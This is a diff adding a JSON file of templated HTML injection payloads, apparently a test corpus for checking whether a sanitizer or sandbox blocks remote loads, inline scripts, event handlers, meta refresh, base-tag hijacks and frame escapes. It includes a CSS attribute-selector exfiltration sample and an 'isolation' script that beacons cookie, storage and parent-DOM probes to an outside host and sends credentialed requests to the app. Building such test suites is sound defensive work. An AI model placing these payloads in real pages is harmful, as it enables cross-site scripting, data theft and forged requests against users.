@@ -1,0 +1,293 @@
+{
+  "mark": "document.body.setAttribute('data-pwned-{V}','1');new Image().src='{A}'",
+  "passive": [
+    {
+      "name": "img",
+      "kind": "Remote",
+      "directive": "img-src",
+      "head": "",
+      "body": "<img src=\"{A}\" alt=\"\">"
+    },
+    {
+      "name": "img-srcset",
+      "kind": "Remote",
+      "directive": "img-src",
+      "head": "",
+      "body": "<img srcset=\"{A} 1x\" alt=\"\">"
+    },
+    {
+      "name": "picture-source",
+      "kind": "Remote",
+      "directive": "img-src",
+      "head": "",
+      "body": "<picture><source srcset=\"{A}\"><img alt=\"\"></picture>"
+    },
+    {
+      "name": "input-image",
+      "kind": "Remote",
+      "directive": "img-src",
+      "head": "",
+      "body": "<input type=\"image\" src=\"{A}\" alt=\"\">"
+    },
+    {
+      "name": "video-poster",
+      "kind": "Remote",
+      "directive": "img-src",
+      "head": "",
+      "body": "<video poster=\"{A}\" width=\"10\" height=\"10\"></video>"
+    },
+    {
+      "name": "svg-image",
+      "kind": "Remote",
+      "directive": "img-src",
+      "head": "",
+      "body": "<svg width=\"10\" height=\"10\"><image href=\"{A}\" width=\"10\" height=\"10\"/></svg>"
+    },
+    {
+      "name": "video-src",
+      "kind": "Remote",
+      "directive": "media-src",
+      "head": "",
+      "body": "<video src=\"{A}\" preload=\"auto\"></video>"
+    },
+    {
+      "name": "audio-src",
+      "kind": "Remote",
+      "directive": "media-src",
+      "head": "",
+      "body": "<audio src=\"{A}\" preload=\"auto\"></audio>"
+    },
+    {
+      "name": "object",
+      "kind": "Remote",
+      "directive": "object-src",
+      "head": "",
+      "body": "<object data=\"{A}\" width=\"10\" height=\"10\"></object>"
+    },
+    {
+      "name": "embed",
+      "kind": "Remote",
+      "directive": "object-src",
+      "head": "",
+      "body": "<embed src=\"{A}\" width=\"10\" height=\"10\">"
+    },
+    {
+      "name": "iframe",
+      "kind": "Remote",
+      "directive": "frame-src",
+      "head": "",
+      "body": "<iframe src=\"{A}\"></iframe>"
+    },
+    {
+      "name": "link-stylesheet",
+      "kind": "Remote",
+      "directive": "style-src",
+      "head": "<link rel=\"stylesheet\" href=\"{A}\">",
+      "body": ""
+    },
+    {
+      "name": "link-preload-font",
+      "kind": "Remote",
+      "directive": "font-src",
+      "head": "<link rel=\"preload\" as=\"font\" type=\"font/woff2\" crossorigin href=\"{A}\">",
+      "body": ""
+    },
+    {
+      "name": "link-prefetch",
+      "kind": "Remote",
+      "directive": "default-src",
+      "head": "<link rel=\"prefetch\" href=\"{A}\">",
+      "body": ""
+    },
+    {
+      "name": "link-modulepreload",
+      "kind": "Remote",
+      "directive": "script-src",
+      "head": "<link rel=\"modulepreload\" href=\"{A}\">",
+      "body": ""
+    },
+    {
+      "name": "script-src",
+      "kind": "Remote",
+      "directive": "script-src",
+      "head": "",
+      "body": "<script src=\"{A}\"></script>"
+    },
+    {
+      "name": "style-import",
+      "kind": "InlineStyle",
+      "directive": "style-src",
+      "head": "",
+      "body": "<style>@import url(\"{A}\");</style>"
+    },
+    {
+      "name": "style-background",
+      "kind": "InlineStyle",
+      "directive": "style-src",
+      "head": "",
+      "body": "<style>#marker{background-image:url(\"{A}\")}</style>"
+    },
+    {
+      "name": "style-attribute",
+      "kind": "InlineStyle",
+      "directive": "style-src",
+      "head": "",
+      "body": "<div style=\"width:10px;height:10px;background-image:url('{A}')\"></div>"
+    },
+    {
+      "name": "css-exfil",
+      "kind": "InlineStyle",
+      "directive": "style-src",
+      "head": "",
+      "body": "<input id=\"secret\" value=\"s3cret\"><style>input[value^=\"s\"]{background-image:url(\"{A}\")}</style>"
+    },
+    {
+      "name": "font-face",
+      "kind": "InlineStyle",
+      "directive": "style-src",
+      "head": "",
+      "body": "<style>@font-face{font-family:hostile;src:url(\"{A}\")}#marker{font-family:hostile}</style>"
+    },
+    {
+      "name": "script-inline",
+      "kind": "Script",
+      "directive": "script-src",
+      "head": "",
+      "body": "<script>{MARK}</script>"
+    },
+    {
+      "name": "handler-onerror",
+      "kind": "Script",
+      "directive": "script-src",
+      "head": "",
+      "body": "<img src=\"data:,\" alt=\"\" onerror=\"{MARK}\">"
+    },
+    {
+      "name": "handler-svg-onload",
+      "kind": "Script",
+      "directive": "script-src",
+      "head": "",
+      "body": "<svg width=\"1\" height=\"1\" onload=\"{MARK}\"></svg>"
+    },
+    {
+      "name": "handler-ontoggle",
+      "kind": "Script",
+      "directive": "script-src",
+      "head": "",
+      "body": "<details open ontoggle=\"{MARK}\"><summary>s</summary></details>"
+    },
+    {
+      "name": "app-img",
+      "kind": "App",
+      "directive": "img-src",
+      "head": "",
+      "body": "<img src=\"{P}\" alt=\"\">"
+    },
+    {
+      "name": "app-iframe",
+      "kind": "App",
+      "directive": "frame-src",
+      "head": "",
+      "body": "<iframe src=\"{P}\"></iframe>"
+    },
+    {
+      "name": "app-prefetch",
+      "kind": "App",
+      "directive": "default-src",
+      "head": "<link rel=\"prefetch\" href=\"{P}\">",
+      "body": ""
+    },
+    {
+      "name": "data-iframe",
+      "kind": "Data",
+      "directive": "frame-src",
+      "head": "",
+      "body": "<iframe src=\"data:text/html,%3Cimg%20src%3D%22{A}%22%3E\"></iframe>"
+    },
+    {
+      "name": "dns-prefetch",
+      "kind": "Dns",
+      "directive": "",
+      "head": "<link rel=\"dns-prefetch\" href=\"https://{H}\">",
+      "body": ""
+    },
+    {
+      "name": "preconnect",
+      "kind": "Preconnect",
+      "directive": "",
+      "head": "<link rel=\"preconnect\" href=\"https://{H}\">",
+      "body": ""
+    },
+    {
+      "name": "meta-set-cookie",
+      "kind": "Cookie",
+      "directive": "",
+      "head": "<meta http-equiv=\"set-cookie\" content=\"injected_{RUN}=1; Path=/\">",
+      "body": ""
+    },
+    {
+      "name": "base",
+      "kind": "Base",
+      "directive": "base-uri",
+      "head": "<base href=\"https://{H}/v/base/\">",
+      "body": "<img src=\"base-relative\" alt=\"\">"
+    }
+  ],
+  "singles": [
+    {
+      "name": "meta-refresh",
+      "head": "<meta http-equiv=\"refresh\" content=\"0;url={A}\">",
+      "body": ""
+    },
+    {
+      "name": "click-top",
+      "head": "",
+      "body": "<a id=\"go\" target=\"_top\" href=\"{A}\">go</a>"
+    },
+    {
+      "name": "click-blank",
+      "head": "",
+      "body": "<a id=\"go\" target=\"_blank\" href=\"{A}\">go</a>"
+    },
+    {
+      "name": "click-javascript",
+      "head": "",
+      "body": "<a id=\"go\" href=\"javascript:document.body.setAttribute('data-pwned-{V}','1')\">go</a>"
+    },
+    {
+      "name": "click-ping",
+      "head": "",
+      "body": "<a id=\"go\" href=\"#clicked\" ping=\"{A}\">go</a>"
+    },
+    {
+      "name": "click-base",
+      "head": "<base href=\"https://{H}/v/\">",
+      "body": "<a id=\"go\" href=\"relative-target\">go</a>"
+    },
+    {
+      "name": "click-link",
+      "head": "",
+      "body": "<a id=\"go\" href=\"{A}\">go</a>"
+    },
+    {
+      "name": "form-get",
+      "head": "",
+      "body": "<form action=\"{A}\"><input name=\"q\" value=\"secret\"><button id=\"go\">send</button></form>"
+    },
+    {
+      "name": "form-post-app",
+      "head": "",
+      "body": "<form method=\"post\" action=\"{APP}/api/action?run={RUN}\"><input name=\"q\" value=\"x\"><button id=\"go\">send</button></form>"
+    },
+    {
+      "name": "click-app-get",
+      "head": "",
+      "body": "<a id=\"go\" href=\"{APP}/api/state?run={RUN}\">go</a>"
+    },
+    {
+      "name": "isolation",
+      "head": "",
+      "body": "<script>\n(function () {\n  var base = 'https://{H}/v/isolation?';\n  function beacon(k, v) { new Image().src = base + encodeURIComponent(k) + '=' + encodeURIComponent(v); }\n  function probe(k, f) {\n    var v;\n    try { v = 'allowed:' + String(f()).slice(0, 60); } catch (e) { v = 'denied:' + e.name; }\n    beacon(k, v);\n  }\n  beacon('script', 'ran');\n  probe('parent_dom', function () { return parent.document.documentElement.outerHTML.length; });\n  probe('parent_storage', function () { return parent.localStorage.length; });\n  probe('own_storage', function () { return localStorage.length; });\n  probe('own_cookie', function () { return document.cookie; });\n  probe('top_location_read', function () { return top.location.href; });\n  probe('window_open', function () {\n    var w = window.open('https://{RUN}-popup.{S}/v/popup');\n    if (!w) { throw new TypeError('null window'); }\n    return 'window';\n  });\n  parent.postMessage('hostile-{RUN}', '*');\n  beacon('postmessage', 'sent');\n  fetch('{APP}/api/state?run={RUN}', { credentials: 'include' })\n    .then(function (r) { return r.text(); })\n    .then(function (t) { beacon('fetch_read', 'allowed:' + t.slice(0, 40)); },\n          function (e) { beacon('fetch_read', 'denied:' + e.name); });\n  fetch('{APP}/api/action?run={RUN}', { method: 'POST', credentials: 'include', mode: 'no-cors', body: 'x' })\n    .then(function () { beacon('fetch_post', 'sent'); },\n          function (e) { beacon('fetch_post', 'denied:' + e.name); });\n  setTimeout(function () {\n    probe('top_navigate', function () { top.location.href = 'https://{RUN}-topnav.{S}/v/topnav'; return 'assigned'; });\n  }, 500);\n})();\n</script>"
+    }
+  ]
+}
